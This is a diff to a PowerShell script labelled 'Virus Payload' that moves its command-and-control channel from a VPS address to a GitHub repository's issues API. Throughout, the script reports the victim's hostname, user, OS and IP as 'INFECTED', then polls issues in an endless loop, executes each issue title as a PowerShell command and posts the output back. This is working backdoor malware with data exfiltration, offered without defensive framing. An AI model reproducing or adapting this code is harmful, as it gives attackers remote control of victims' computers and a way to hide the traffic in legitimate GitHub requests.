@@ -1,6 +1,9 @@
-# ===== Virus Payload - Remote Command Execution =====
+# ===== Virus Payload - GitHub Based =====
 
-$VPS_URL = "http://YOUR_VPS_IP:8080"
+$OWNER = "phkong2134-sudo"
+$REPO = "virus-vps"
+$API = "https://api.github.com/repos/$OWNER/$REPO"
+$TOKEN = "YOUR_GITHUB_TOKEN"  # Add your GitHub token here
 
 # Gather system info
 $hostname = $env:COMPUTERNAME
@@ -11,9 +14,12 @@ $time = Get-Date -Format "yyyy-MM-dd HH:mm:ss"
 
 $body = "HOSTNAME=$hostname`nUSER=$username`nOS=$os`nIP=$ip`nTIME=$time`nSTATUS=INFECTED"
 
+# Report to GitHub
 try {
-    Invoke-WebRequest -Uri "$VPS_URL/report" -Method POST -Body $body -UseBasicParsing
-    Write-Host "Report sent to VPS"
+    $headers = @{ Authorization = "token $TOKEN"; "Content-Type" = "application/json" }
+    $payload = @{ title = "REPORT: $hostname"; body = $body } | ConvertTo-Json
+    Invoke-RestMethod -Uri "$API/issues" -Method POST -Headers $headers -Body $payload
+    Write-Host "Report sent to GitHub"
 } catch {
     Write-Host "Report failed: $_"
 }
@@ -23,24 +29,26 @@ Write-Host "Entering command loop..."
 
 while ($true) {
     try {
-        $resp = Invoke-WebRequest -Uri "$VPS_URL/get_command" -UseBasicParsing
-        $cmd = ($resp.Content | ConvertFrom-Json).command
-        
-        if ($cmd) {
+        $issues = Invoke-RestMethod -Uri "$API/issues?labels=command&state=open&per_page=1" -Headers $headers
+        if ($issues.Count -gt 0) {
+            $cmd = $issues[0].title -replace "^CMD: ", ""
             Write-Host "Executing: $cmd"
             
-            # Execute the command and capture output
+            # Execute command and capture output
             $output = & powershell -Command $cmd 2>&1 | Out-String
             
-            # Send output back to VPS
-            $reportBody = "CMD=$cmd`nOUTPUT=$output`nTIME=$(Get-Date -Format 'yyyy-MM-dd HH:mm:ss')"
-            Invoke-WebRequest -Uri "$VPS_URL/report" -Method POST -Body $reportBody -UseBasicParsing
-            Write-Host "Command output sent to VPS"
+            # Send output back to GitHub
+            $outputPayload = @{ title = "CMD-OUTPUT: $cmd"; body = $output } | ConvertTo-Json
+            Invoke-RestMethod -Uri "$API/issues" -Method POST -Headers $headers -Body $outputPayload
+            Write-Host "Command output sent to GitHub"
+            
+            # Close the command issue
+            Invoke-RestMethod -Uri "$API/issues/$($issues[0].number)" -Method PATCH -Headers $headers -Body (@{ state = "closed" } | ConvertTo-Json)
         }
     } catch {
         Write-Host "Poll error: $_"
     }
     
-    # Wait 5 seconds between polls
-    Start-Sleep -Seconds 5
+    # Wait 10 seconds between polls
+    Start-Sleep -Seconds 10
 }
